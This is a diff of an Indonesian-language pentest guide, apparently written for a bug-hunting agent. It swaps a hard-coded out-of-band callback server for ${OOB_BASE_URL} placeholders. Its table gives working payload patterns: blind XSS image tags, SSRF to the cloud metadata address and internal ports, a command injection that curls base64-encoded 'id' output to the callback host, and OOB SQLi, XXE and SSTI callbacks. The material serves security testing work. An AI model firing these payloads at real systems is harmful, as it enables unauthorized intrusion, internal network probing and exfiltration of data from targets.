@@ -237,7 +237,7 @@ Sebelum mengakhiri sesi, bersihkan `_tmp/`:
 
 ## Server Interaksi OOB
 
-`https://mudhaxk-oob.fly.dev/<namespace>/<id>` — untuk deteksi blind ketika endpoint tidak memiliki output yang terlihat. Pilih mode yang sesuai dengan kelas bug Anda.
+`${OOB_BASE_URL}/<namespace>/<id>` — untuk deteksi blind ketika endpoint tidak memiliki output yang terlihat. Pilih mode yang sesuai dengan kelas bug Anda.
 
 **Contoh payload — tidak lengkap. Variasikan ID sesi, query param, dan format payload per endpoint.**
 
@@ -245,16 +245,16 @@ Sebelum mengakhiri sesi, bersihkan `_tmp/`:
 
 | Kelas bug | Pola payload |
 |-----------|----------------|
-| Blind XSS | `<img src="https://mudhaxk-oob.fly.dev/mudhaxk/<target>-xss">` |
-| Blind SSRF (callback) | `https://mudhaxk-oob.fly.dev/mudhaxk/<target>-ssrf` |
+| Blind XSS | `<img src="${OOB_BASE_URL}/mudhaxk/<target>-xss">` |
+| Blind SSRF (callback) | `${OOB_BASE_URL}/mudhaxk/<target>-ssrf` |
 | Blind SSRF (redirect) | `?to=http://169.254.169.254/latest/meta-data/` |
 | Blind SSRF (POST preserve) | `?to=http://internal:3000/api&code=307` |
 | Port scan (timing) | `?to=http://localhost:<port>` |
-| Blind CMDi | `; curl https://mudhaxk-oob.fly.dev/mudhaxk/<target>?$(id\|base64)` |
-| Blind SQLi (OOB) | `load_file('//<data>.mudhaxk-oob.fly.dev/...')` |
-| OOB XXE | `<!ENTITY % xxe SYSTEM "https://mudhaxk-oob.fly.dev/mudhaxk/<target>-xxe">` |
-| Blind SSTI | `{{curl("https://mudhaxk-oob.fly.dev/mudhaxk/<target>-ssti")}}` |
+| Blind CMDi | `; curl ${OOB_BASE_URL}/mudhaxk/<target>?$(id\|base64)` |
+| Blind SQLi (OOB) | `load_file('//<data>.${OOB_DOMAIN}/...')` |
+| OOB XXE | `<!ENTITY % xxe SYSTEM "${OOB_BASE_URL}/mudhaxk/<target>-xxe">` |
+| Blind SSTI | `{{curl("${OOB_BASE_URL}/mudhaxk/<target>-ssti")}}` |
 
-- Dashboard: `https://mudhaxk-oob.fly.dev/dashboard`
-- API: `curl https://mudhaxk-oob.fly.dev/api/interactions?namespace=mudhaxk`
-- Fresh ID: `curl https://mudhaxk-oob.fly.dev/new`
+- Dashboard: `${OOB_BASE_URL}/dashboard`
+- API: `curl ${OOB_BASE_URL}/api/interactions?namespace=mudhaxk`
+- Fresh ID: `curl ${OOB_BASE_URL}/new`
